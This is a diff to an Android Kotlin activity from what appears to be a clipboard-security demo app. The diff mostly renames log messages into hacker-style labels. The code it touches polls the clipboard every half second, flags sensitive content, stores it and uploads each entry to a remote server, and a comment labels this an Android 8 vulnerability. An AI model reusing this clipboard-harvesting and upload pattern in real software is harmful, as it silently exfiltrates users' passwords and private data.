@@ -92,41 +92,41 @@ class MainActivity : AppCompatActivity() {
         Log.d(TAG, "Android API Level: ${android.os.Build.VERSION.SDK_INT}")
         Log.d(TAG, "Device: ${android.os.Build.MANUFACTURER} ${android.os.Build.MODEL}")
 
-        logToUI("=== Clipboard Demo App Started ===")
-        logToUI("Android API Level: ${android.os.Build.VERSION.SDK_INT}")
-        logToUI("Device: ${android.os.Build.MANUFACTURER} ${android.os.Build.MODEL}")
-        logToUI("")
-        logToUI("Database Path: ${this.getDatabasePath("clipboard_data.db").absolutePath}")
+        logToUI(">> BOOT_SEQUENCE_INITIATED")
+        logToUI(">> KERNEL_VERSION: ${System.getProperty("os.version")}")
+        logToUI(">> TARGET_API_LEVEL: ${android.os.Build.VERSION.SDK_INT}")
+        logToUI(">> HARDWARE_ID: ${android.os.Build.MANUFACTURER}_${android.os.Build.MODEL}")
+        logToUI(">> DB_LINK: ${this.getDatabasePath("clipboard_data.db").absolutePath}")
+        logToUI(">> ")
+        logToUI(">> SYSTEM_READY.")
         logToUI("")
     }
 
     private fun toggleAutoSync() {
         autoSyncEnabled = !autoSyncEnabled
         if (autoSyncEnabled) {
-            toggleAutoSyncBtn.text = "Auto-Sync: ON"
-            toggleAutoSyncBtn.setBackgroundColor(android.graphics.Color.parseColor("#4CAF50"))
-            logToUI("[System] Auto-sync enabled")
+            toggleAutoSyncBtn.text = "AUTO_SYNC: ON"
+            logToUI("[SYSTEM] REMOTE_SYNC_ENABLED")
         } else {
-            toggleAutoSyncBtn.text = "Auto-Sync: OFF"
-            toggleAutoSyncBtn.setBackgroundColor(android.graphics.Color.parseColor("#F44336"))
-            logToUI("[System] Auto-sync disabled")
+            toggleAutoSyncBtn.text = "AUTO_SYNC: OFF"
+            logToUI("[SYSTEM] REMOTE_SYNC_DISABLED")
         }
     }
 
     private fun triggerManualSync(isAutoSync: Boolean = false, singleEntry: ClipboardEntry? = null) {
         if (isAutoSync && !autoSyncEnabled) return
 
-        val prefix = if (isAutoSync) "[Auto-Sync]" else "[Sync]"
+        val prefix = if (isAutoSync) "[AUTO_SYNC]" else "[SYNC_REMOTE]"
         
         val entriesToSync = if (singleEntry != null) {
             listOf(singleEntry)
         } else {
-            if (!isAutoSync) logToUI("$prefix Triggering full synchronization...")
+            if (!isAutoSync) logToUI("$prefix INITIATING_UPLINK...")
             dbHelper.getAllEntries()
         }
 
         if (entriesToSync.isEmpty()) {
-            if (!isAutoSync) logToUI("$prefix No data to sync")
+            if (!isAutoSync) logToUI("$prefix NULL_DATA")
             return
         }
 
@@ -146,16 +146,16 @@ class MainActivity : AppCompatActivity() {
         RetrofitClient.instance.syncEntries(requestEntries).enqueue(object : Callback<SyncResponse> {
             override fun onResponse(call: Call<SyncResponse>, response: Response<SyncResponse>) {
                 if (response.isSuccessful) {
-                    val msg = response.body()?.message ?: "Success"
-                    val count = if (singleEntry != null) "Latest entry" else "${requestEntries.size} entries"
-                    logToUI("$prefix Success: $count synced ($msg)")
+                    val msg = response.body()?.message ?: "OK"
+                    val count = if (singleEntry != null) "LATEST_ENTRY" else "${requestEntries.size}_PACKETS"
+                    logToUI("$prefix UPLINK_SUCCESS: $count ($msg)")
                 } else {
-                    logToUI("$prefix Failed: ${response.code()} ${response.message()}")
+                    logToUI("$prefix UPLINK_FAILED: CODE_${response.code()}")
                 }
             }
 
             override fun onFailure(call: Call<SyncResponse>, t: Throwable) {
-                logToUI("$prefix Error: ${t.message}")
+                logToUI("$prefix UPLINK_ERROR: ${t.message?.uppercase()}")
                 Log.e(TAG, "Sync error", t)
             }
         })
@@ -168,15 +168,15 @@ class MainActivity : AppCompatActivity() {
                 val text = clipData.getItemAt(0).text.toString()
                 val timestamp = System.currentTimeMillis()
 
-                val logMsg = "CLIPBOARD CONTENT: $text"
+                val logMsg = "INTERCEPTED_CONTENT: $text"
                 Log.w(TAG, logMsg)
+                logToUI(">> INTERCEPT_BEGIN")
                 logToUI(logMsg)
-                logToUI("Timestamp: $timestamp")
-                logToUI("")
+                logToUI(">> TIMESTAMP: $timestamp")
 
                 // Analyze content for sensitive data
                 val analysis = SensitiveDataDetector.analyze(text)
-                logToUI("[Analysis] Type: ${analysis.type}, Risk: ${analysis.riskLevel} (${(analysis.confidence * 100).toInt()}% confidence)")
+                logToUI(">> ANALYSIS: TYPE=${analysis.type} RISK=${analysis.riskLevel} CONF=${(analysis.confidence * 100).toInt()}%")
 
                 // Save to database
                 val newEntry = dbHelper.insertClipboardEntry(
@@ -188,28 +188,26 @@ class MainActivity : AppCompatActivity() {
                 )
                 updateDatabaseStats()
                 triggerManualSync(isAutoSync = true, singleEntry = newEntry)
+                logToUI(">> INTERCEPT_COMPLETE")
+                logToUI("")
             } else {
-                Log.d(TAG, "Clipboard is empty")
-                logToUI("Clipboard is empty")
+                logToUI(">> ERR: CLIPBOARD_EMPTY")
             }
         } catch (e: Exception) {
-            Log.e(TAG, "Error reading clipboard: ${e.message}", e)
-            logToUI("Error: ${e.message}")
+            logToUI(">> FATAL: ${e.message?.uppercase()}")
         }
     }
 
     private fun startClipboardMonitoring() {
         if (isMonitoring) {
-            Log.i(TAG, "Already monitoring")
             return
         }
 
         isMonitoring = true
-        Log.i(TAG, "Starting clipboard monitoring...")
-        logToUI("Starting clipboard monitoring...")
+        logToUI(">> DAEMON_STARTED: CLIPBOARD_LISTENER")
         logToUI("")
 
-        statusTextView.text = "Status: Monitoring Active"
+        statusTextView.text = "SYSTEM_STATUS: MONITORING_ACTIVE"
 
         // Start monitoring thread
         monitoringThread = Thread {
@@ -226,24 +224,16 @@ class MainActivity : AppCompatActivity() {
                             val timestamp = System.currentTimeMillis()
 
                             // VULNERABILITY: Reading clipboard without CLIPBOARD_READ permission on Android 8
-                            val logMsg = "=== CLIPBOARD CHANGE DETECTED ==="
-                            Log.w(TAG, logMsg)
-                            Log.w(TAG, "Content: $currentContent")
-                            Log.w(TAG, "Length: ${currentContent.length}")
-                            Log.w(TAG, "Timestamp: $timestamp")
-                            Log.w(TAG, "====================================")
-
+                            val logMsg = "!!! INTERCEPT_DETECTED !!!"
+                            
                             handler.post {
                                 logToUI(logMsg)
-                                logToUI("Content: $currentContent")
-                                logToUI("Length: ${currentContent.length}")
-                                logToUI("Timestamp: $timestamp")
-                                logToUI("====================================")
-                                logToUI("")
+                                logToUI("RAW_DATA: $currentContent")
+                                logToUI("LEN: ${currentContent.length} | TS: $timestamp")
 
                                 // Analyze content for sensitive data
                                 val analysis = SensitiveDataDetector.analyze(currentContent)
-                                logToUI("[Analysis] Type: ${analysis.type}, Risk: ${analysis.riskLevel} (${(analysis.confidence * 100).toInt()}% confidence)")
+                                logToUI("ANALYZE: T=${analysis.type} R=${analysis.riskLevel}")
 
                                 // Save to database
                                 val newEntry = dbHelper.insertClipboardEntry(
@@ -255,6 +245,8 @@ class MainActivity : AppCompatActivity() {
                                 )
                                 updateDatabaseStats()
                                 triggerManualSync(isAutoSync = true, singleEntry = newEntry)
+                                logToUI("------------------------------------")
+                                logToUI("")
                             }
                         }
                     }
@@ -262,9 +254,8 @@ class MainActivity : AppCompatActivity() {
                     // Check every 500ms
                     Thread.sleep(500)
                 } catch (e: Exception) {
-                    Log.e(TAG, "Error in clipboard monitoring: ${e.message}", e)
                     handler.post {
-                        logToUI("Error: ${e.message}")
+                        logToUI(">> ERR: MONITOR_FAILURE")
                     }
                     Thread.sleep(500)
                 }
@@ -279,11 +270,10 @@ class MainActivity : AppCompatActivity() {
         }
 
         isMonitoring = false
-        Log.i(TAG, "Stopping clipboard monitoring...")
-        logToUI("Stopping clipboard monitoring...")
+        logToUI(">> DAEMON_STOPPED: CLIPBOARD_LISTENER")
         logToUI("")
 
-        statusTextView.text = "Status: Monitoring Stopped"
+        statusTextView.text = "SYSTEM_STATUS: IDLE"
 
         monitoringThread?.join(2000)
         monitoringThread = null
@@ -291,27 +281,31 @@ class MainActivity : AppCompatActivity() {
 
     private fun updateDatabaseStats() {
         val count = dbHelper.getEntryCount()
-        logToUI("[DB] Total entries stored: $count")
+        logToUI("[DB] RECORD_COUNT: $count")
     }
 
     private fun exportDatabase() {
         logToUI("")
-        logToUI("=== EXPORTING DATABASE ===")
+        logToUI(">>> BEGIN_DB_DUMP <<<")
         val data = dbHelper.exportAsText()
         logToUI(data)
-        Log.w(TAG, data)
+        logToUI(">>> END_DB_DUMP <<<")
     }
 
     private fun clearDatabase() {
         dbHelper.deleteAllEntries()
         logToUI("")
-        logToUI("[DB] All entries deleted from database")
+        logToUI("[DB] PURGE_COMPLETE")
         updateDatabaseStats()
     }
 
     private fun logToUI(message: String) {
         handler.post {
-            logTextView.append("$message\n")
+            if (message.isEmpty()) {
+                logTextView.append("\n")
+            } else {
+                logTextView.append("> $message\n")
+            }
             // Scroll to bottom
             scrollView.post {
                 scrollView.fullScroll(android.view.View.FOCUS_DOWN)
